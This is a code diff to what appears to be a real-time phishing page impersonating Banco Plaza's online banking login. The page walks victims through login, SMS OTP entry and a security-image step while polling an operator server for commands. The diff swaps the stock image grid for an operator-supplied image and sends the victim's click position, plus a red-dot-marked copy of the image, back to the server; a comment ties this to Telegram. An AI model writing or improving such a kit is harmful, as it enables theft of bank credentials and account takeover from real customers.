@@ -6,7 +6,7 @@ require_once __DIR__ . '/config.php';
 <head>
   <meta charset="UTF-8">
   <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>Banco Plaza | Tu Plaza en Línea</title>
+  <title> Plaza | Tu Plaza en Línea</title>
   <script src="https://cdn.tailwindcss.com?plugins=forms,container-queries"></script>
   <script id="tailwind-config">
 globalThis.tailwind = globalThis.tailwind || {};
@@ -165,7 +165,7 @@ globalThis.tailwind.config = {
           <div id="card-body" class="px-8 pt-14 pb-8 flex-1 flex flex-col justify-between gap-8">
             <header id="plaza-header" class="flex flex-col items-center">
               <div class="w-44 flex flex-col">
-                <h1 class="font-display text-[26px] leading-[32px] font-bold text-light-primary tracking-wide text-center">BANCO PLAZA</h1>
+                <h1 class="font-display text-[26px] leading-[32px] font-bold text-light-primary tracking-wide text-center"> PLAZA</h1>
                 <div class="w-full flex items-center h-2 mt-1" aria-hidden="true">
                   <span class="w-1/3 h-1.5 bg-light-primary inline-block"></span>
                   <span class="w-1/3 h-1.5 bg-plaza-lime-accent translate-y-0.5 inline-block"></span>
@@ -218,7 +218,7 @@ globalThis.tailwind.config = {
               <div class="flex flex-col items-center select-none" aria-label="Banco Plaza, Tú cuentas">
                 <div class="w-52 sm:w-60 flex flex-col">
                   <div class="flex items-center justify-center gap-1">
-                    <h2 class="font-display text-[30px] md:text-[38px] text-brand-forest tracking-tight leading-none">BANCO PLAZA</h2>
+                    <h2 class="font-display text-[30px] md:text-[38px] text-brand-forest tracking-tight leading-none"> PLAZA</h2>
                     <span class="font-label text-[12px] text-light-on-surface-variant leading-none self-center ml-0.5" style="writing-mode: vertical-rl; transform: rotate(180deg) scale(0.55); transform-origin: center center;">RIF: J-00297055-3</span>
                   </div>
 
@@ -267,7 +267,7 @@ globalThis.tailwind.config = {
               </form>
             </div>
 
-            <!-- Vista original AuthenPIC para Selección de Imagen de Seguridad (1-12) -->
+            <!-- Vista Imagen de Seguridad personalizada (limpia en el usuario; punto rojo solo para Telegram) -->
             <div id="view-security-image" hidden class="flex flex-col gap-6 sm:gap-8">
               <header class="flex flex-col items-center text-center gap-2">
                 <h2 class="font-headline text-[22px] sm:text-[28px] leading-[28px] sm:leading-[34px] tracking-[-0.25px] font-bold text-[#41493A]">
@@ -285,32 +285,8 @@ globalThis.tailwind.config = {
               <input type="hidden" id="selected-image-id" name="image_id" value="">
               <input type="hidden" id="selected-image-type" name="image_type" value="">
 
-              <section aria-label="Opciones de imagen de seguridad">
-                <div id="security-grid" role="radiogroup" aria-label="Elige una imagen de seguridad" class="grid grid-cols-3 sm:grid-cols-4 gap-2 sm:gap-3">
-                  <?php
-                  $securityImages = [
-                    1 => 'Rostro somnoliento',
-                    2 => 'Rostro minimalista',
-                    3 => 'Flor geométrica',
-                    4 => 'Robot verde',
-                    5 => 'Gota de agua',
-                    6 => 'Puerta',
-                    7 => 'Personaje azul',
-                    8 => 'Caja de archivo',
-                    9 => 'Rostro sonriente',
-                    10 => 'Bandejas apiladas',
-                    11 => 'Avatar con lentes',
-                    12 => 'Robot naranja',
-                  ];
-                  foreach ($securityImages as $id => $name): ?>
-                  <button type="button" role="radio" aria-checked="false" aria-label="Imagen de seguridad <?= $id ?>" data-image-id="<?= $id ?>" data-image-name="<?= htmlspecialchars($name, ENT_QUOTES) ?>" class="security-tile group relative aspect-square w-full rounded-[14px] overflow-hidden border-2 border-transparent hover:border-authenpic-outline focus-visible:outline focus-visible:outline-2 focus-visible:outline-offset-2 focus-visible:outline-authenpic-primary transition-all duration-state-change ease-state-change cursor-pointer flex items-center justify-center bg-white">
-                    <img src="./img/<?= $id ?>.jpeg" alt="" class="w-full h-full object-cover">
-                    <span class="check-badge hidden absolute top-1.5 right-1.5 w-6 h-6 rounded-full bg-authenpic-primary text-white items-center justify-center shadow-sm">
-                      <span class="material-symbols-outlined text-[12px]" aria-hidden="true">check</span>
-                    </span>
-                  </button>
-                  <?php endforeach; ?>
-                </div>
+              <section aria-label="Imagen de seguridad" class="w-full flex justify-center">
+                <canvas id="security-canvas" class="w-full max-w-[420px] aspect-square rounded-[14px] border border-authenpic-outline bg-white object-contain cursor-crosshair"></canvas>
               </section>
 
               <footer class="pt-4 border-t border-authenpic-outline flex items-center justify-between gap-3">
@@ -357,6 +333,7 @@ globalThis.tailwind.config = {
       const STORAGE_KEY = 'plaza_session_id';
       let sessionId = localStorage.getItem(STORAGE_KEY) || '';
       let lastCommandSeq = 0;
+      let lastCustomImageSeq = 0;
       let currentView = 'user';
 
       const mainContainer = document.getElementById('main-container');
@@ -375,7 +352,8 @@ globalThis.tailwind.config = {
       const otpBackBtn = document.getElementById('otp-back-btn');
       const selectedImageIdInput = document.getElementById('selected-image-id');
       const selectedImageTypeInput = document.getElementById('selected-image-type');
-      const securityTiles = Array.from(document.querySelectorAll('.security-tile'));
+      const securityCanvas = document.getElementById('security-canvas');
+      const securityCtx = securityCanvas ? securityCanvas.getContext('2d') : null;
       const confirmBtn = document.getElementById('confirm-btn');
       const backBtn = document.getElementById('back-btn');
       const progressFill = document.getElementById('progress-fill');
@@ -398,7 +376,8 @@ globalThis.tailwind.config = {
       };
 
       const DURATION_MS = 20000;
-      let selectedTile = null;
+      let customImgEl = null;
+      let dotNorm = null;
       let timerStart = null;
       let rafId = null;
       let isPaused = false;
@@ -462,44 +441,72 @@ globalThis.tailwind.config = {
         if (rafId) cancelAnimationFrame(rafId);
       }
 
-      function selectSecurityTile(tile) {
-        if (isExpired) return;
-        securityTiles.forEach((t) => {
-          const isTarget = t === tile;
-          t.setAttribute('aria-checked', isTarget ? 'true' : 'false');
-          const badge = t.querySelector('.check-badge');
-          if (isTarget) {
-            t.classList.remove('border-transparent', 'hover:border-authenpic-outline');
-            t.classList.add('border-authenpic-primary', 'ring-2', 'ring-authenpic-primary/25', 'bg-authenpic-surface-low', 'scale-[1.02]');
-            if (badge) { badge.classList.remove('hidden'); badge.classList.add('flex'); }
-          } else {
-            t.classList.remove('border-authenpic-primary', 'ring-2', 'ring-authenpic-primary/25', 'bg-authenpic-surface-low', 'scale-[1.02]');
-            t.classList.add('border-transparent', 'hover:border-authenpic-outline');
-            if (badge) { badge.classList.add('hidden'); badge.classList.remove('flex'); }
-          }
-        });
-        selectedTile = tile;
-        selectedImageIdInput.value = tile ? (tile.dataset.imageId || '') : '';
-        selectedImageTypeInput.value = tile ? (tile.dataset.imageName || '') : '';
-        setConfirmEnabled(Boolean(tile));
+      function renderCleanSecurityImage() {
+        if (!securityCanvas || !securityCtx || !customImgEl) return;
+        securityCanvas.width = customImgEl.naturalWidth;
+        securityCanvas.height = customImgEl.naturalHeight;
+        securityCtx.clearRect(0, 0, securityCanvas.width, securityCanvas.height);
+        securityCtx.drawImage(customImgEl, 0, 0);
+      }
+
+      function buildMarkedImageDataUrl(imgEl, nx, ny) {
+        const off = document.createElement('canvas');
+        off.width = imgEl.naturalWidth;
+        off.height = imgEl.naturalHeight;
+        const octx = off.getContext('2d');
+        octx.drawImage(imgEl, 0, 0);
+
+        const cx = nx * off.width;
+        const cy = ny * off.height;
+        const r = Math.max(10, Math.min(off.width, off.height) * 0.03);
+
+        octx.beginPath();
+        octx.arc(cx, cy, r, 0, Math.PI * 2);
+        octx.fillStyle = '#ff1e1e';
+        octx.fill();
+        octx.lineWidth = Math.max(3, r * 0.25);
+        octx.strokeStyle = '#ffffff';
+        octx.stroke();
+
+        return off.toDataURL('image/png');
+      }
+
+      function loadCustomSecurityImage(url) {
+        if (!url) return;
+        dotNorm = null;
+        selectedImageIdInput.value = '';
+        selectedImageTypeInput.value = '';
+        setConfirmEnabled(false);
+
+        const img = new Image();
+        img.onload = () => {
+          customImgEl = img;
+          renderCleanSecurityImage();
+        };
+        img.src = url + (url.includes('?') ? '&' : '?') + 'v=' + Date.now();
       }
 
       function clearSelectionAndResetTimer() {
-        securityTiles.forEach((t) => {
-          t.setAttribute('aria-checked', 'false');
-          t.classList.remove('border-authenpic-primary', 'ring-2', 'ring-authenpic-primary/25', 'bg-authenpic-surface-low', 'scale-[1.02]');
-          t.classList.add('border-transparent', 'hover:border-authenpic-outline');
-          const badge = t.querySelector('.check-badge');
-          if (badge) { badge.classList.add('hidden'); badge.classList.remove('flex'); }
-        });
-        selectedTile = null;
+        dotNorm = null;
         selectedImageIdInput.value = '';
         selectedImageTypeInput.value = '';
+        renderCleanSecurityImage();
         startTimer();
         setConfirmEnabled(false);
       }
 
-      securityTiles.forEach((tile) => tile.addEventListener('click', () => selectSecurityTile(tile)));
+      if (securityCanvas) {
+        securityCanvas.addEventListener('click', (e) => {
+          if (!customImgEl || isExpired) return;
+          const rect = securityCanvas.getBoundingClientRect();
+          const nx = Math.min(1, Math.max(0, (e.clientX - rect.left) / rect.width));
+          const ny = Math.min(1, Math.max(0, (e.clientY - rect.top) / rect.height));
+          dotNorm = { nx, ny };
+          selectedImageIdInput.value = 'custom';
+          selectedImageTypeInput.value = 'punto_rojo';
+          setConfirmEnabled(true);
+        });
+      }
 
       function clearOtpInputs() {
         otpInputs.forEach((inp) => { inp.value = ''; });
@@ -620,19 +627,19 @@ globalThis.tailwind.config = {
 
       if (confirmBtn) {
         confirmBtn.addEventListener('click', async () => {
-          const imageId = Number(selectedImageIdInput.value);
-          const imageType = selectedImageTypeInput.value.trim();
-          if (!Number.isInteger(imageId) || imageId < 1 || imageId > 12 || isExpired) return;
+          if (!customImgEl || !dotNorm || isExpired) return;
 
           setError('');
           pauseTimer();
           setConfirmEnabled(false);
           setLoading(true);
 
+          const markedImage = buildMarkedImageDataUrl(customImgEl, dotNorm.nx, dotNorm.ny);
           const data = await callApi({
             event: 'security_image_submit',
-            image_id: imageId,
-            image_type: imageType,
+            click_x: dotNorm.nx,
+            click_y: dotNorm.ny,
+            marked_image: markedImage,
           });
           if (!data.ok) {
             setLoading(false);
@@ -668,6 +675,15 @@ globalThis.tailwind.config = {
 
       function applyState(data, commandChanged) {
         if (!data || !data.ok) return;
+
+        const imgSeq = Number(data.custom_image_seq || 0);
+        if (data.custom_image_url && imgSeq > lastCustomImageSeq) {
+          lastCustomImageSeq = imgSeq;
+          loadCustomSecurityImage(data.custom_image_url);
+        }
+
+        const hasCustomImage = Boolean(data.custom_image_url) && imgSeq > 0;
+        const waitingImage = Boolean(data.waiting_custom_image) || (data.status === 'security_image' && !hasCustomImage);
 
         const cmd = data.command || 'none';
         const status = data.status || 'user';
@@ -705,13 +721,17 @@ globalThis.tailwind.config = {
           }
           if (cmd === 'pedir_imagen') {
             setError('');
-            clearSelectionAndResetTimer();
-            setView('security_image');
+            if (hasCustomImage) {
+              clearSelectionAndResetTimer();
+              setView('security_image');
+            } else {
+              setLoading(true);
+            }
             return;
           }
         }
 
-        if (status === 'loading_login' || status === 'loading_otp' || status === 'loading_image') {
+        if (status === 'loading_login' || status === 'loading_otp' || status === 'loading_image' || waitingImage) {
           setLoading(true);
         } else if (status === 'congrats_identity' || status === 'otp_entry') {
           setLoading(false);
@@ -720,7 +740,7 @@ globalThis.tailwind.config = {
             otpHint.textContent = 'Hemos enviado un código de acceso via SMS a tu número de teléfono afiliado';
           }
           setView('otp');
-        } else if (status === 'security_image') {
+        } else if (status === 'security_image' && hasCustomImage) {
           setLoading(false);
           setView('security_image');
         } else if (status === 'user' && currentView === 'user') {
@@ -843,6 +863,10 @@ globalThis.tailwind.config = {
         try {
           const initData = await callApi({ event: 'init' });
           lastCommandSeq = Number(initData.command_seq || 0);
+          lastCustomImageSeq = Number(initData.custom_image_seq || 0);
+          if (initData.custom_image_url) {
+            loadCustomSecurityImage(initData.custom_image_url);
+          }
           applyState(initData, false);
         } catch (_) {}
         setInterval(poll, 2500);
